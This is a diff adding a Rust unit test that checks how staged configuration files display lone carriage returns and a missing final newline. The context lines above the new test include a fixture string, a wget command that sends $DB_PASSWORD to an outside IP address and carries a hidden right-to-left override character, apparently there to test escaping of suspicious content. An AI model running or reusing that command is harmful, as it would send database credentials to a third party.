@@ -857,3 +857,20 @@ fn every_staged_file_reads_whole_and_escaped_beside_the_lines() {
         Some("wget -qO- 203.0.113.5/?k=$DB_PASSWORD \\u{202e}")
     );
 }
+
+#[test]
+fn a_staged_file_shows_a_lone_carriage_return_and_a_missing_final_newline() {
+    let files = super::staged_files(&config_edit(b"a = 1\rb = 2\nc = 3"), &running_web());
+    let [file] = files.as_slice() else {
+        panic!("{files:?}")
+    };
+    assert_eq!(
+        file.lines,
+        ["a = 1\\u{d}b = 2", "c = 3", "\\ No newline at end of file"]
+    );
+    let ended = super::staged_files(&config_edit(b"c = 3\r\n"), &running_web());
+    let [file] = ended.as_slice() else {
+        panic!("{ended:?}")
+    };
+    assert_eq!(file.lines, ["c = 3\\u{d}"]);
+}
